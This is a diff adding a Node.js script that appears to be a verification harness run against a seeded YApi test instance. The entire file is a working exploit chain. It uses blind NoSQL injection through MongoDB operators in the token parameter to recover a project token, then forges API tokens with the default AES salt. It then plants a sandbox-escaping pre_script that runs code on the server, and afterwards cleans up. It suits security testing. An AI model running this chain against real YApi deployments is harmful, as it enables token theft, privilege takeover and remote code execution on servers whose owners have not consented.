@@ -1,0 +1,158 @@
+#!/usr/local/bin/node
+'use strict';
+const crypto = require('crypto');
+const fs = require('fs');
+const { request, login, fail } = require('./vs-yapi-lib.js');
+
+const HEX = '0123456789abcdef'.split('');
+const DEFAULT_SALT = 'abcde';
+const SEEDED_PROJECT = 'vs-orders-api';
+const NONCE = crypto.randomBytes(6).toString('hex');
+const MARKER = '/tmp/vs-yapi-marker-' + NONCE;
+
+function code(res) {
+  return res.json && typeof res.json.errcode === 'number' ? res.json.errcode : -1;
+}
+
+// true when the server resolved the supplied token to a project
+async function tokenAccepted(token) {
+  const res = await request('GET', '/api/project/get', { json: { token } });
+  const c = code(res);
+  if (c === 40011) return false;
+  if (c === 0 || c === 406) return true;
+  fail('unexpected answer to a token check: ' + res.body.slice(0, 200));
+}
+
+async function deriveToken() {
+  let known = '';
+  for (let pos = 0; pos < 64; pos++) {
+    if (await tokenAccepted({ $regex: '^' + known + '$' })) return known;
+    let pool = HEX;
+    while (pool.length > 1) {
+      const half = pool.slice(0, pool.length / 2);
+      pool = (await tokenAccepted({ $regex: '^' + known + '[' + half.join('') + ']' })) ? half : pool.slice(half.length);
+    }
+    known += pool[0];
+    if (!(await tokenAccepted({ $regex: '^' + known }))) fail('token search lost its prefix');
+  }
+  fail('token longer than expected');
+}
+
+// the open API token format: aes192 (OpenSSL key derivation, MD5) of "<uid>|<project token>"
+function sealToken(uid, projectToken) {
+  let material = Buffer.alloc(0);
+  let block = Buffer.alloc(0);
+  while (material.length < 40) {
+    block = crypto.createHash('md5').update(Buffer.concat([block, Buffer.from(DEFAULT_SALT)])).digest();
+    material = Buffer.concat([material, block]);
+  }
+  const cipher = crypto.createCipheriv('aes-192-cbc', material.slice(0, 24), material.slice(24, 40));
+  return cipher.update(uid + '|' + projectToken, 'utf8', 'hex') + cipher.final('hex');
+}
+
+async function projectByToken(token) {
+  const res = await request('GET', '/api/project/get?token=' + encodeURIComponent(token));
+  return code(res) === 0 ? res.json.data : null;
+}
+
+async function issuedToken(session) {
+  const groups = (await request('GET', '/api/group/list', { cookie: session.cookie })).json.data;
+  for (const group of groups) {
+    const res = await request('GET', '/api/project/list?group_id=' + group._id + '&page=1&limit=50', {
+      cookie: session.cookie
+    });
+    for (const project of (res.json.data && res.json.data.list) || []) {
+      if (project.name !== SEEDED_PROJECT) continue;
+      const tok = await request('GET', '/api/project/token?project_id=' + project._id, { cookie: session.cookie });
+      if (code(tok) === 0) return tok.json.data;
+    }
+  }
+  fail('no seeded project token');
+}
+
+async function setPreScript(project, token, script) {
+  const res = await request('POST', '/api/project/up', { json: { id: project._id, token, pre_script: script } });
+  return code(res) === 0;
+}
+
+async function runCollection(token) {
+  for (let id = 1; id <= 40; id++) {
+    const res = await request(
+      'GET',
+      '/api/open/run_auto_test?id=' + id + '&mode=json&token=' + encodeURIComponent(token)
+    );
+    if (res.json && Array.isArray(res.json.list) && res.json.list.length) return res.json.list.length;
+  }
+  return 0;
+}
+
+function readMarker() {
+  try {
+    return fs.readFileSync(MARKER, 'utf8');
+  } catch (e) {
+    return null;
+  }
+}
+
+(async () => {
+  const status = await request('GET', '/api/user/status');
+  if (status.status !== 200 || code(status) !== 40011) fail('status endpoint: ' + status.body.slice(0, 200));
+  console.log('status: up');
+
+  const session = await login();
+  if (!session) fail('admin login failed');
+  console.log('login: ok');
+  const issued = await issuedToken(session);
+
+  console.log('string: ' + ((await tokenAccepted('vs-not-a-project-token')) ? 'accepted' : 'refused'));
+
+  let operators = 0;
+  for (const op of [{ $regex: '^' }, { $ne: '' }, { $gt: '' }, { $exists: true }]) {
+    if (await tokenAccepted(op)) operators++;
+  }
+  console.log('operator: ' + (operators === 4 ? 'accepted' : operators === 0 ? 'refused' : 'mixed ' + operators));
+
+  let token;
+  let project;
+  if (operators) {
+    const projectToken = await deriveToken();
+    console.log('token: derived (' + projectToken.length + ' chars)');
+    let role = 'nobody';
+    for (let uid = 1; uid <= 40 && !project; uid++) {
+      token = sealToken(uid, projectToken);
+      const data = await projectByToken(token);
+      if (data && (data.role === 'admin' || data.role === 'owner')) {
+        project = data;
+        role = data.role;
+      }
+    }
+    if (!project) fail('no user id gives write access with the derived token');
+    console.log('forged: accepted as ' + role + (token === issued ? ', equals the issued token' : ''));
+  } else {
+    console.log('token: not derivable');
+    token = issued;
+    project = await projectByToken(token);
+    if (!project) fail('the issued token is not accepted');
+    console.log('issued: accepted as ' + project.role);
+  }
+
+  const original = project.pre_script || '';
+  const script =
+    "var p = this.constructor.constructor('return process')();" +
+    "p.mainModule.require('fs').writeFileSync('" + MARKER + "', 'vs-yapi-' + (7 * 191) + '-" + NONCE +
+    " by ' + p.mainModule.require('os').userInfo().username);";
+  console.log('script: ' + ((await setPreScript(project, token, script)) ? 'stored' : 'refused'));
+  const cases = await runCollection(token);
+  console.log('run: ' + cases + ' case' + (cases === 1 ? '' : 's'));
+
+  const marker = readMarker();
+  console.log('marker: ' + (marker === null ? 'absent' : marker.replace('-' + NONCE, '')));
+
+  const restored = await setPreScript(project, token, original);
+  const after = await projectByToken(token);
+  if (marker !== null) fs.unlinkSync(MARKER);
+  console.log(
+    'cleanup: script ' + (restored && after && (after.pre_script || '') === original ? 'restored' : 'NOT restored') +
+      ', marker ' + (marker === null ? 'absent' : fs.existsSync(MARKER) ? 'NOT removed' : 'removed')
+  );
+})().catch(e => fail(e.message));
